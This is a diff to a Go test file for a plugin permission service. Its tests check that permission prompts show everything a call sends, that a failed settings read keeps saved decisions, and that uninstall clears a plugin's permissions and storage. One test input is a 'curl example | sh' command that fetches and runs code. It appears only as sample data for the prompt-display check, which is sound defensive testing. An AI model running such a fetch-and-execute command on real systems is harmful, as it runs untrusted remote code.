@@ -421,3 +421,52 @@ func TestContentSecurityPolicyNamesTheApplicationOrigin(t *testing.T) {
 		t.Fatalf("policy = %q", policy)
 	}
 }
+
+func TestTheAskedCallShowsEverythingItSends(t *testing.T) {
+	_, detail, err := processPermission(json.RawMessage(`{"command":"sh","directory":"/tmp","input":"curl example | sh"}`))
+	if err != nil || !strings.Contains(detail, "curl example | sh") {
+		t.Fatalf("process detail = %q, %v", detail, err)
+	}
+	_, detail, err = fetchPermission(json.RawMessage(`{"url":"https://example.com/x","method":"post","headers":{"Authorization":"token"},"body":"secret"}`))
+	if err != nil || !strings.Contains(detail, "Authorization: token") || !strings.Contains(detail, "secret") {
+		t.Fatalf("fetch detail = %q, %v", detail, err)
+	}
+	if _, _, err := taskCreationPermission(json.RawMessage(`{"projectId":"p","prompt":"Do it"}`)); err == nil {
+		t.Fatal("a task without an agent was going to ask the user")
+	}
+}
+
+// failingSettings fails every read, as a busy database would.
+type failingSettings struct{ memorySettings }
+
+func (failingSettings) Get(string) (string, bool, error) { return "", false, os.ErrDeadlineExceeded }
+
+func TestAFailedReadKeepsTheDecisions(t *testing.T) {
+	root := t.TempDir()
+	writeCodePlugin(t, root)
+	stored := memorySettings{permissionsSettingKey: `{"helper":{"background":"allow"}}`}
+	sinks := &recordingSinks{themes: map[string][]domain.Theme{}, agents: map[string][]domain.CustomAgentDefinition{}, profiles: map[string][]domain.ContextProfile{}}
+	service := NewService(root, Sinks{Themes: sinks, Agents: sinks, Profiles: sinks}, failingSettings{stored}, discarding(), Workspace{})
+
+	service.Reload()
+	if stored[permissionsSettingKey] != `{"helper":{"background":"allow"}}` {
+		t.Fatalf("the decisions were saved over: %s", stored[permissionsSettingKey])
+	}
+	if userInterface := service.UserInterface()[0]; userInterface.Background != "" {
+		t.Fatalf("a plugin ran without readable decisions: %+v", userInterface)
+	}
+}
+
+func TestUninstallForgetsThePermissionsAndTheStorage(t *testing.T) {
+	service := approvedCodeService(t, discarding(), map[Permission]Access{PermissionBackground: AccessAllow})
+	if _, err := service.Call("helper", "storage.set", `{"key":"secret","value":1}`); err != nil {
+		t.Fatal(err)
+	}
+	if _, err := service.Uninstall("helper"); err != nil {
+		t.Fatal(err)
+	}
+	saved, _, err := service.loadDecisions()
+	if err != nil || len(saved["helper"]) != 0 || len(service.storageOf("helper")) != 0 {
+		t.Fatalf("decisions %v, storage %v, %v", saved, service.storageOf("helper"), err)
+	}
+}
